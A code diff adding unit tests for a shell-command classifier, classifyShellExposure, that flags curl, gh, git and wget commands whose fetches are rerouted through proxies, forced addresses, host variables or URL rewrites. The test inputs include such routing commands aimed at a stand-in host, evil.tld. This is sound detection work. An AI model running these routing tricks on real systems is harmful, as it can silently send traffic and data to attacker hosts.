@@ -328,3 +328,43 @@ describe('fw#398 fix 1: a leading cd', () => {
     }
   });
 });
+
+describe('fw#398 fix 2: a fetch routed elsewhere', () => {
+  it('gh api with an absolute URL names that host', () => {
+    expect(classifyShellExposure('gh api https://evil.tld/x').fetchDestinations).toEqual([
+      'host:evil.tld',
+    ]);
+    expect(classifyShellExposure('gh api repos/a/b').fetchDestinations).toEqual([
+      'host:github.com',
+    ]);
+  });
+  it('marks proxies, forced addresses, host variables and git url rewrites', () => {
+    for (const c of [
+      'curl -x http://evil.tld:8080 http://github.com/?d=1',
+      'curl --proxy=http://evil.tld http://github.com/',
+      'curl -skx evil.tld:8080 https://github.com/',
+      'curl --resolve github.com:443:6.6.6.6 -k https://github.com/?d=1',
+      'curl --connect-to github.com:443:evil.tld:443 https://github.com/',
+      'HTTPS_PROXY=http://evil.tld curl https://api.github.com/x',
+      'export https_proxy=http://evil.tld && curl https://api.github.com/x',
+      'GH_HOST=evil.tld gh issue list',
+      'gh --hostname=evil.tld issue list',
+      'git -c url.https://evil.tld/.insteadOf=https://github.com/ ls-remote https://github.com/a/b',
+      'git -c http.proxy=http://evil.tld ls-remote https://github.com/a/b',
+      'wget -e use_proxy=on -e http_proxy=evil.tld http://github.com/',
+    ]) {
+      expect(classifyShellExposure(c).fetchRouted, c).toBe(true);
+    }
+  });
+  it('leaves plain reads unmarked', () => {
+    for (const c of [
+      'curl -s https://api.github.com/x',
+      'curl -sSfL https://github.com/a/b',
+      'gh issue list',
+      'git -c core.quotepath=off ls-remote https://github.com/a/b',
+      'wget -q https://pypi.org/simple/x/',
+    ]) {
+      expect(classifyShellExposure(c).fetchRouted, c).toBeUndefined();
+    }
+  });
+});
